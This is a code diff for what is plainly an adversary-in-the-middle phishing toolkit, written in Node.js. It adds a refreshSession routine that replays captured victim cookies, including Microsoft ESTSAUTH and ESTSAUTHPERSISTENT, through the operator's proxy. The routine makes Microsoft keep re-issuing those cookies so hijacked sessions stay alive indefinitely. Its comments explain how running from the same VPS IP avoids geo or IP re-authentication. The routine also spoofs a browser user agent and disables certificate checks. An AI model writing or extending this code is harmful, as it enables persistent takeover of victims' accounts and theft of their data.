@@ -7,6 +7,7 @@
 const fs = require('fs');
 const path = require('path');
 const tls = require('tls');
+const https = require('https');
 const crypto = require('crypto');
 const { EventEmitter } = require('events');
 // `require('electron')` under plain node returns the binary path *string*, not
@@ -73,6 +74,8 @@ class Engine extends EventEmitter {
     this.requests = [];
     this.maxRequests = options.maxRequests || 500;
     this.openExternal = options.openExternal || ((url) => (shell ? shell.openExternal(url) : console.log('[open]', url)));
+    // Injectable for tests: (url, { cookie, path }) -> { status, headers, setCookie }.
+    this.refreshFetch = options.refreshFetch || null;
     this.lureDir = options.lureDir || path.join(this.root, 'lures');
     // Injected from Electron's safeStorage; absent under a plain-node smoke run.
     this.safeStorage = options.safeStorage || null;
@@ -656,6 +659,88 @@ class Engine extends EventEmitter {
 
   mintLiveLink(id) {
     return this.openLiveSession(id, { open: false, ttlMs: Engine.COPY_LINK_TTL_MS });
+  }
+
+  // Keep a jar warm, so Microsoft keeps sliding ESTSAUTH/ESTSAUTHPERSISTENT
+  // instead of the capture dying on its own clock. One server-side hit through
+  // our own proxy: the app's target loads, upstream re-issues its cookies, and
+  // the relay snapshots them back into the session. The browser expiry
+  // (`persistMs`) is then only a safety net, not the lifetime of the jar.
+  //
+  // Runs from the VPS, which is also the IP Microsoft already saw for this
+  // session (the victim came through the proxy), so no geo/IP re-auth.
+  async refreshSession(id) {
+    const { cookies, targetUrl } = this.buildLiveContext(id);
+    const jar = new Map();
+    for (const c of cookies) if (c && c.name) jar.set(c.name, c.value);
+    // The proxy maps a request to its session by this cookie; a capture normally
+    // carries it, but never rely on that.
+    if (!jar.has('__sable_sid')) jar.set('__sable_sid', id);
+    const before = new Set((this.db.latestCookies(id) || { cookies: [] }).cookies.map((c) => c.name));
+
+    let status = 0;
+    let url = targetUrl;
+    for (let hop = 0; hop <= 4; hop++) {
+      const res = await this.requestOnce(url, jar);
+      status = res.status;
+      for (const raw of res.setCookie) {
+        const pair = String(raw).split(';')[0];
+        const eq = pair.indexOf('=');
+        if (eq < 1) continue;
+        const name = pair.slice(0, eq).trim();
+        const value = pair.slice(eq + 1);
+        if (/max-age=0/i.test(raw) || /expires=thu, 01 jan 1970/i.test(raw)) jar.delete(name);
+        else jar.set(name, value);
+      }
+      const loc = res.headers.location;
+      if (res.status < 300 || res.status >= 400 || !loc) break;
+      try { url = new URL(loc, url).href; } catch (err) { break; }
+    }
+    // The relay snapshots on its own; this only reports whether anything moved.
+    const after = (this.db.latestCookies(id) || { cookies: [] }).cookies.map((c) => c.name);
+    return { ok: status > 0 && status < 400, status, added: after.filter((n) => !before.has(n)).length, at: Date.now() };
+  }
+
+  requestOnce(url, jar) {
+    const u = new URL(url);
+    const path = `${u.pathname}${u.search}`;
+    const cookie = [...jar].map(([n, v]) => `${n}=${v}`).join('; ');
+    if (this.refreshFetch) return this.refreshFetch(url, { cookie, path });
+    return new Promise((resolve, reject) => {
+      const req = https.request({
+        host: '127.0.0.1',
+        port: u.port || (u.protocol === 'http:' ? 80 : 443),
+        servername: u.hostname,
+        path,
+        method: 'GET',
+        // Our own listener: the lab cert is the app CA, prod is ACME.
+        rejectUnauthorized: false,
+        timeout: 20000,
+        headers: {
+          host: u.host,
+          cookie,
+          accept: 'text/html,application/xhtml+xml',
+          'accept-language': 'en-US,en;q=0.9',
+          'user-agent': this.refreshUserAgent ||
+            'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:146.0) Gecko/20100101 Firefox/146.0'
+        }
+      }, (res) => {
+        const chunks = [];
+        let size = 0;
+        res.on('data', (c) => {
+          if (size < 65536) { chunks.push(c); size += c.length; }
+        });
+        res.on('end', () => resolve({
+          status: res.statusCode,
+          headers: res.headers,
+          setCookie: [].concat(res.headers['set-cookie'] || []),
+          body: Buffer.concat(chunks).toString('utf8')
+        }));
+      });
+      req.on('timeout', () => req.destroy(new Error('keepalive timeout')));
+      req.on('error', reject);
+      req.end();
+    });
   }
 
   // Resolve a phishlet's `live_target` (an ORIGIN url like
